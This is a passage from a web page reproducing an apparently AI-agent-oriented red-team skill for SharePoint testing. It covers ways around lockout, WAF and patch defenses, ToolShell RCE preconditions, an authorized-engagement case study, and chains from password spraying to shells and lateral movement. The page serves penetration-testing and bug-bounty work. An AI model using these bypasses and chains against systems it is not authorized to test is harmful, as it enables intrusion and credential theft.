POST); security-wise broadcasts farm topology in error messages.</li></ol><hr><h4>Bypass Techniques</h4><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Defense</th><th scope="col" style="text-align:left">Bypass / Recon Strategy</th></tr></thead><tbody><tr><td style="text-align:left">Branded <code>customlogin.aspx</code> with lockout / CAPTCHA / MFA</td><td style="text-align:left"><code>/_vti_bin/Authentication.asmx</code> legacy SOAP — none of those protections apply</td></tr><tr><td style="text-align:left"><code>WWW-Authenticate: NTLM</code> requires authenticated callers</td><td style="text-align:left">Default IIS <code>extendedProtection=None</code> lets you elicit the Type-2 challenge anonymously — see <code>hunt-ntlm-info</code></td></tr><tr><td style="text-align:left"><code>MicrosoftSharePointTeamServices</code> header stripped at ELB</td><td style="text-align:left">Body of <code>/_layouts/15/start.aspx</code> leaks version anyway; also <code>/_api/contextinfo</code>&#x27;s <code>LibraryVersion</code></td></tr><tr><td style="text-align:left"><code>/_vti_bin/lists.asmx</code> 403 (SharedAccess.asmx / Authentication.asmx still open)</td><td style="text-align:left">Different services have different ACLs; enumerate all asmx separately</td></tr><tr><td style="text-align:left"><code>/_api/web/CurrentUser</code> 401 with stack-trace JSON</td><td style="text-align:left">Stack traces leak even on auth-deny responses; combine with version disclosure</td></tr><tr><td style="text-align:left">Anonymous <code>__REQUESTDIGEST</code> issued (ToolShell precondition)</td><td style="text-align:left">Pair with anonymous ToolPane POST + unencrypted ViewState; the deserialization sink yields RCE without machineKey — machineKey is then dumped by the shell for persistent re-exploitation</td></tr><tr><td style="text-align:left">Custom error pages set</td><td style="text-align:left">Trigger different code paths (XML-shaped ViewState → dual-parser error differential — see <code>hunt-aspnet</code>)</td></tr><tr><td style="text-align:left">WAF blocks <code>&lt;</code> in query</td><td style="text-align:left">Move payload to Cookie / Referer / SOAP body — request validator doesn&#x27;t reach those contexts</td></tr><tr><td style="text-align:left"><code>Microsoft.SharePoint.WebPartPages.DataFormWebPart</code> blocked via SafeControl patch</td><td style="text-align:left">Enumerate SafeControl list; find a subclass that bypasses the inheritance gate</td></tr><tr><td style="text-align:left">HTTP/2 H2.CL smuggling</td><td style="text-align:left">AWS ALBs often don&#x27;t advertise <code>h2</code> ALPN — close that family early via <code>openssl s_client -alpn h2,http/1.1</code></td></tr><tr><td style="text-align:left">Authenticate.aspx wraps <code>Source=</code> in ReturnUrl</td><td style="text-align:left">Test post-auth behavior with valid creds; pre-auth chain wraps everything safely</td></tr></tbody></table></div><hr><h4>Gate 0 Validation</h4><p>Before writing the report:</p><ol><li><strong>What can the attacker DO right now?</strong><ul><li>Authentication.asmx anonymous + no rate limit → <strong>Critical</strong> (unbounded credential validation; password spray + UPN format from NTLM = end-to-end ATO path)</li><li>Full ToolShell precondition chain (anon GET + anon FormDigest + anon POST + unencrypted VS) + EoL SP2013 → <strong>Critical</strong> (RCE via well-documented public exploit chain, no patch will ship)</li><li>NTLM Type-2 AD topology disclosure + default-Windows hostname → <strong>Medium</strong></li><li>SP2013 EoL alone → <strong>Medium-Low</strong> (compliance / hygiene; bug-bounty programs vary — some accept, many reject)</li><li><code>download.aspx</code> URL echo without confirmed Collaborator callback → <strong>NOT SSRF — retract</strong></li></ul></li><li><strong>Have you reproduced the full chain to attacker-attainable impact?</strong><ul><li>For Authentication.asmx: 10-burst test with uniform timing (proves no rate limit) is sufficient. Don&#x27;t actually crack a credential.</li><li>For ToolShell: precondition chain (steps a+b+c) is sufficient. Don&#x27;t deliver a malicious payload.</li><li>For NTLM: AV-pair decode showing AD-topology fields is sufficient.</li></ul></li><li><strong>Can you reproduce in &lt;10 minutes from a clean shell?</strong><ul><li>Authentication.asmx: 2 curl commands.</li><li>ToolShell precondition: 3 curl commands.</li><li>NTLM Type-2: 1 Python snippet (the AV-pair decoder).</li></ul></li></ol><hr><h4>Real Impact Examples</h4><h5>Scenario A — a authorized SharePoint engagement against an EoL on-prem farm</h5><p>Target: <code>https://target-portal.example/</code> — SharePoint Server 2013 build <code>15.0.5545.1000</code> (KB5002381 / final EoL April 2023 CU). Tenant = a system-integrator tenant (Swiss &lt;ParentCorp&gt; importer) inside a corporate global AD (<code>customer.parent-corp.example</code>). Server hostname <code>WIN-XXXXXXXXXXX</code> (default Windows installer pattern).</p><p>11 findings shipped: 3 Critical, 2 Medium, 6 Low/Info. The three Criticals:</p><ol><li><strong>Authentication.asmx anonymous credential brute-force</strong> — 10-burst test showed uniform 0.6-0.9 s timing with no rate limit, no lockout, no CAPTCHA, no MFA challenge. Identical 431-byte responses.</li><li><strong>HTTP request smuggling TE.CL</strong> — 5/5 trials showed 12.18 s back-end hang vs 0.16 s baseline. 4 additional obfuscation variants (space-before-colon, trailing-space, lowercase, mixed-case) showed 6.16 s hang — each bypassing simple WAF rules.</li><li><strong>ToolShell precondition chain</strong> — anonymous GET ToolPane.aspx (200) + anonymous POST <code>/_api/contextinfo</code> (200, valid FormDigest) + anonymous POST ToolPane.aspx with digest (200, no auth challenge) + <code>__VIEWSTATEENCRYPTED=&quot;&quot;</code>. Permanent zero-day on EoL SP2013.</li></ol><p>Plus Medium-tier: NTLM Type-2 disclosure of full AD topology (<code>customer.parent-corp.example</code>, <code>WIN-XXXXXXXXXXX</code>); SP2013 EoL exposure.</p><h5>Scenario B — <code>/_layouts/15/download.aspx?SourceUrl=</code> recognized correctly as NOT-SSRF (saved-time example)</h5><p>Same target. Initial scan flagged <code>download.aspx?SourceUrl=http://oob.example.com/</code> as SSRF because the server echoed the URL in the 500 error title (<code>&quot;The Web application at http://oob.example.com/ could not be found&quot;</code>). 38 Collaborator-tagged payloads across 12+ URL-accepting SP parameters → zero DNS/HTTP callbacks. Conclusion: <code>download.aspx</code> is an SP-internal <code>SPWebApplication</code> / <code>SPFile</code> resolver, NOT a generic URL fetcher. The &quot;echo&quot; is server-side error-string formatting. Saved from reporting an N/A finding by following the <code>hunt-ssrf</code> OOB-Or-It-Didn&#x27;t-Happen Gate.</p><h5>Scenario C — CVE-2019-0604 patch verification via Picker.aspx</h5><p>Same target. Feeding <code>Microsoft.SharePoint.WebPartPages.DataFormWebPart</code> (the canonical CVE-2019-0604 deserialization gadget) to Picker.aspx returned <code>&quot;Only PickerDialog types can be used with the dialog. The type should be configured as a safecontrol in this site.&quot;</code> — meaning the type EXISTS and is reachable through reflection, but the dialog framework&#x27;s <code>instanceof PickerDialog</code> patch correctly rejects it. The patch IS in place for the original CVE-2019-0604 vector. The class-existence enumeration itself becomes recon for any future CVE-2019-0604-family chain that doesn&#x27;t go through the inheritance gate.</p><hr><h4>Cross-references</h4><ul><li><strong>Authentication.asmx legacy SOAP login</strong> → see <code>hunt-auth-bypass</code> Legacy-Protocol Matrix for the WordPress-XMLRPC equivalent pattern.</li><li><strong>NTLM Type-2 AD-topology disclosure</strong> → see <code>hunt-ntlm-info</code> for AV-pair decoder + severity rubric.</li><li><strong>ViewState dual-parser anti-pattern, machineKey recovery, request validator bypass</strong> → see <code>hunt-aspnet</code>.</li><li><strong>HTTP request smuggling on AWS ELB + IIS</strong> → see <code>hunt-http-smuggling</code>.</li><li><strong>OOB confirmation of any SSRF claim on SP</strong> → see <code>hunt-ssrf</code> OOB-Or-It-Didn&#x27;t-Happen Gate.</li><li><strong>Engagement-type confirmation before treating hygiene findings as bug-bounty submissions</strong> → see <code>bb-methodology</code> PART 0 Mode-Confirmation Gate.</li></ul><hr><h4>Pitfalls</h4><ul><li><strong>SharePoint version disclosure without CVE</strong> — knowing the SP version is informational. Need a matching exploitable CVE.</li><li><strong>/_layouts/ accessible but no anonymous operations</strong> — path reachability is recon. Need anonymous read/write/execute.</li><li><strong>EoL SharePoint without exploitation</strong> — &quot;SharePoint 2013 is EoL&quot; is a hygiene finding, not a vulnerability. Need demonstrated exploit.</li><li><strong>FormDigest anonymous issuance</strong> — <code>_api/contextinfo</code> returning FormDigest anonymously is a precondition for ToolShell, not a standalone bug.</li><li><strong>Modern vs Classic auth</strong> — SharePoint Online uses Modern Auth (OAuth). On-prem SP may use Classic (NTLM/Kerberos). Different attack surfaces.</li></ul><hr><h4>Verification</h4><ul><li>Every promoted finding states the expected behavior, the observed response, and the negative control that rules out a false positive.</li><li>Impact is demonstrated with the minimum state change necessary; a status code, banner, or scanner label alone is not a finding.</li><li>Requests, responses, UTC timestamps, and tool versions are recorded beneath <code>${OUTPUT_DIR:-./output}</code> so a reviewer can reproduce the claim.</li></ul><hr><h4>Related Skills &amp; Chains</h4><ul><li><strong><code>hunt-auth-bypass</code></strong> — Legacy SOAP <code>/_vti_bin/Authentication.asmx</code> accepts anonymous Login calls on misconfigured farms. Chain primitive: SharePoint anon SOAP login probe → if response yields cookie or success differential → <code>hunt-auth-bypass</code> brute-force matrix (username enumeration via timing, password spray with low-and-slow against the same SOAP endpoint that bypasses ADFS-level lockout) → valid cred → <code>/_layouts/15/</code> authenticated surface.</li><li><strong><code>hunt-ntlm-info</code></strong> — Every SharePoint farm advertises <code>WWW-Authenticate: NTLM</code> anonymously on <code>/_vti_bin/</code>. Chain primitive: SharePoint NTLM Type-2 challenge capture → <code>hunt-ntlm-info</code> AV_PAIR decode yields NetBIOS domain + internal DNS forest + DC hostname → feed domain into <code>m365-entra-attack</code> ROPC user-enumeration spray on tenant tied to that domain.</li><li><strong><code>hunt-aspnet</code></strong> — SharePoint is ASP.NET Webforms under the covers; ViewState, machineKey, and SafeControl reflection all apply. Chain primitive: SharePoint version disclosure → confirm patch level missing → <code>hunt-aspnet</code> ViewState dual-parser MAC-bypass → deserialization gadget → RCE in <code>w3wp.exe</code> as farm account.</li><li><strong><code>hunt-rce</code></strong> — ToolShell precondition chain (CVE-2025-53770) is the current high-impact SP RCE path. Chain primitive: ToolShell preconditions met (<code>/_layouts/15/ToolPane.aspx?DisplayMode=Edit</code> reachable via the CVE-2025-49706 auth bypass — a crafted <code>Referer</code> header pointing at ToolPane.aspx — + version vulnerable) → <code>hunt-rce</code> deserialization gadget chain → SYSTEM/farm-account shell → <code>m365-entra-attack</code> lateral via stolen on-prem service-account token to Entra-synced identity.</li><li><strong><code>triage-validation</code></strong> — SharePoint farms generate a lot of &quot;looks like a finding&quot; hygiene noise (FormDigest issuance, version disclosure, extension blocklist quirks). Chain primitive: run every SP finding through the 7-Question Gate before reporting — most version-disclosure-only findings die at &quot;is this actually exploitable on this farm&quot; without a paired CVE PoC.</li><li><strong><code>password-spray-methodology</code></strong> — Universal password spray pipeline across all protocols + error code differentials</li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-sharepoint">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hunt-sharepoint</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 0060ac5035bb2b41c9c1df02aa9e6a95911daf197a27590f9905dc195f20c74c</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
